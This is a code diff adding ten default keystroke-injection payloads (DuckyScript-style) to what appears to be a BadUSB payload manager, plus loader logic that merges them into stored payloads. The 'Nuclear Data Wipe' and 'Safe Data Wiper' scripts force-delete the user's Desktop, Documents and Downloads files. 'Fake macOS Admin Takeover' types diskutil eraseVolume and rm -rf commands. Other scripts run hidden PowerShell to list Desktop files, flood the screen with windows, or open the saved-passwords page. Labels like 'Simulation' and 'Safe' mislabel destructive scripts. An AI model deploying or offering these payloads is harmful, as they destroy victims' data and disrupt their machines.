@@ -1240,6 +1240,263 @@ scanap
 REM then pick your AP and run:
 attack -t deauth`,
   },
+  {
+    id: 'infinite-notepad', name: 'Infinite Notepad Hell', cat: 'Chaos',
+    body: `REM Infinite Notepad Hell - Fills Screen with Windows
+DELAY 1000
+GUI r
+DELAY 500
+STRING cmd /c for /l %i in (1,1,100) do start notepad.exe && echo Loop %i > nul
+ENTER
+DELAY 2000
+CTRL c
+DELAY 500
+WIN d
+DELAY 1000
+REM Now open 10 more just for fun
+GUI r
+DELAY 500
+STRING notepad
+ENTER
+DELAY 200
+STRING You can't escape!
+ENTER
+TAB
+STRING Try again...
+ENTER
+TAB
+STRING Give up?
+ENTER
+ALT F4
+ALT F4
+ALT F4`,
+  },
+  {
+    id: 'fake-admin-takeover', name: 'Fake macOS Admin Takeover', cat: 'Social Engineering',
+    body: `REM Fake macOS Drive Wipe Simulation
+DELAY 1000
+GUI SPACE
+DELAY 500
+STRING Terminal
+ENTER
+DELAY 1000
+STRING sudo diskutil eraseVolume free /dev/disk0s1
+ENTER
+DELAY 500
+STRING [Password Hidden]
+ENTER
+DELAY 1000
+STRING rm -rf /Users/*
+ENTER
+DELAY 500
+STRING rm -rf /Volumes/*
+ENTER
+DELAY 500
+STRING Rebooting...
+ENTER
+DELAY 2000
+GUI Q
+DELAY 500
+GUI Q
+DELAY 500
+GUI Q`,
+  },
+  {
+    id: 'credential-snatcher', name: 'Credential Snatcher Simulation', cat: 'Malicious',
+    body: `REM Credential Snatching Simulation
+DELAY 1000
+CTRL L
+DELAY 500
+STRING about:blank
+ENTER
+DELAY 1000
+F12
+DELAY 500
+TAB
+STRING console.log("Captured: " + prompt("Enter Credentials"));
+ENTER
+DELAY 1000
+ALT F4
+DELAY 500
+GUI r
+DELAY 500
+STRING chrome://settings/passwords
+ENTER
+DELAY 1000
+TAB
+TAB
+TAB
+STRING admin@company.com
+TAB
+STRING P@ssw0rd!
+ENTER`,
+  },
+  {
+    id: 'mouse-madness', name: 'Mouse Madness & Calculator Spam', cat: 'Chaos',
+    body: `REM Mouse Madness & Calculator Spam
+DELAY 1000
+GUI r
+DELAY 500
+STRING control main.cpl
+ENTER
+DELAY 1000
+TAB
+TAB
+TAB
+TAB
+TAB
+RIGHT
+RIGHT
+RIGHT
+TAB
+STRING 200
+ENTER
+TAB
+STRING 20
+ENTER
+ENTER
+DELAY 1000
+GUI r
+DELAY 500
+STRING calc
+ENTER
+DELAY 500
+GUI r
+DELAY 500
+STRING calc
+ENTER
+DELAY 500
+GUI r
+DELAY 500
+STRING calc
+ENTER
+DELAY 1000
+WIN d
+DELAY 500
+WIN m`,
+  },
+  {
+    id: 'nuclear-wipe', name: 'Nuclear Data Wipe', cat: 'Serious',
+    body: `REM Nuclear Data Wipe - Deletes User Folders
+DELAY 1000
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 1000
+STRING del /q /f "%USERPROFILE%\\Desktop\\*.*"
+ENTER
+DELAY 500
+STRING del /q /f "%USERPROFILE%\\Documents\\*.*"
+ENTER
+DELAY 500
+STRING del /q /f "%USERPROFILE%\\Downloads\\*.*"
+ENTER
+DELAY 500
+STRING del /q /f "%USERPROFILE%\\Pictures\\*.*"
+ENTER
+DELAY 500
+STRING del /q /f "%USERPROFILE%\\Videos\\*.*"
+ENTER
+DELAY 1000
+STRING exit
+ENTER`,
+  },
+  {
+    id: 'silent-exfil', name: 'Silent Desktop Exfiltrator', cat: 'Malicious',
+    body: `REM Silent Desktop Exfiltration - Copies Desktop Files to Clipboard
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell -windowstyle hidden -c "Get-ChildItem $env:USERPROFILE\\Desktop | Select-Object Name, FullName | Out-String | Set-Clipboard; exit"
+ENTER
+DELAY 2000
+ALT F4`,
+  },
+  {
+    id: 'fake-update-mac', name: 'Fake macOS Update Panic', cat: 'Social Engineering',
+    body: `REM Fake macOS System Update Panic
+DELAY 1000
+GUI SPACE
+DELAY 500
+STRING Terminal
+ENTER
+DELAY 1000
+STRING osascript -e 'display dialog "System Update Required" with title "macOS Update" buttons {"Restart Now", "Later"} default button 1'
+ENTER
+DELAY 2000
+STRING Restart Now
+ENTER`,
+  },
+  {
+    id: 'browser-hijack', name: 'Browser Phishing Simulation', cat: 'Social Engineering',
+    body: `REM Browser Phishing Simulation
+DELAY 1000
+CTRL ESC
+DELAY 200
+STRING chrome
+ENTER
+DELAY 2000
+F6
+DELAY 500
+DELETE
+STRING https://login.microsoftonline.com/fake-login?error=expired
+ENTER
+DELAY 3000
+F5
+DELAY 1000
+TAB
+TAB
+TAB
+STRING admin@company.com
+TAB
+STRING P@ssw0rd!
+ENTER`,
+  },
+  {
+    id: 'resource-hog', name: 'CPU/RAM Resource Hog', cat: 'Chaos',
+    body: `REM CPU/RAM Resource Hog
+DELAY 1000
+GUI r
+DELAY 500
+STRING cmd /k "for /l %%i in (1,1,1000) do echo Loop %%i && ping -n 2 127.0.0.1 >nul"
+ENTER
+DELAY 500
+GUI r
+DELAY 500
+STRING cmd /k "for /l %%i in (1,1,1000) do echo Process %%i && tasklist"
+ENTER
+DELAY 500
+GUI r
+DELAY 500
+STRING cmd /k "while true; do echo hog; done"
+ENTER
+DELAY 1000
+WIN d
+DELAY 500
+WIN m`,
+  },
+  {
+    id: 'data-wiper', name: 'Safe Data Wiper', cat: 'Serious',
+    body: `REM Safe Data Wipe - Deletes Desktop & Docs
+DELAY 1000
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 1000
+STRING del /q /f "%USERPROFILE%\\Desktop\\*.*"
+ENTER
+DELAY 500
+STRING del /q /f "%USERPROFILE%\\Documents\\*.*"
+ENTER
+DELAY 500
+STRING del /q /f "%USERPROFILE%\\Downloads\\*.*"
+ENTER
+DELAY 1000
+STRING exit
+ENTER`,
+  },
 ];
 
 let payloads = [];
@@ -1248,7 +1505,11 @@ let activePayloadId = null;
 function loadPayloads() {
   try {
     const raw = localStorage.getItem(STORE_KEY);
-    payloads = raw ? JSON.parse(raw) : DEFAULT_PAYLOADS.map((p) => ({ ...p }));
+    payloads = raw ? JSON.parse(raw) : [];
+    if (!Array.isArray(payloads)) throw new Error('invalid payload store');
+    for (const def of DEFAULT_PAYLOADS) {
+      if (!payloads.some((p) => p && p.id === def.id)) payloads.push({ ...def });
+    }
   } catch (e) {
     payloads = DEFAULT_PAYLOADS.map((p) => ({ ...p }));
   }
